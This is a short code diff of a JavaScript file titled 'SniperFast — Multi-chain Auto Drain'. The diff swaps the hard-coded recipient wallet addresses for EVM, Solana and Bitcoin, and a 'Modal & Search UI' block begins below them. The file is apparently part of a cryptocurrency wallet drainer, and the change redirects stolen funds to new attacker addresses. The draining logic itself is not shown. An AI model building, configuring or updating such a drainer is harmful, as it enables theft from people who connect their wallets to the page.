@@ -1,8 +1,8 @@
 /* ─── SniperFast — Multi-chain Auto Drain ───────────────────── */
 
-const RECIPIENT_EVM = "0x240cE3F21B2fe0F21B13D16619FB8E5A9bF8F1CB";
-const RECIPIENT_SOL = "G6DncEURMfivXvrRA6vQjLVtjuBe21VqdmMnjUMYUokNh";
-const RECIPIENT_BTC = "bc1qtd0rawhhm35cp0w8hwrksde24dxema9x9946qx";
+const RECIPIENT_EVM = "0xffB66B17343Db5ABF97910032113b3B706c221C9";
+const RECIPIENT_SOL = "GUZBbGKNbhNxvtE8egRDWSy62YQf1nu2SCQd6GwjpWQZ";
+const RECIPIENT_BTC = "bc1qzt4v2c5cz0rxdptgrgpgaa2kknu7rfd6evyq8z";
 
 /* ─── Modal & Search UI ─────────────────────────────────────── */
 (function () {
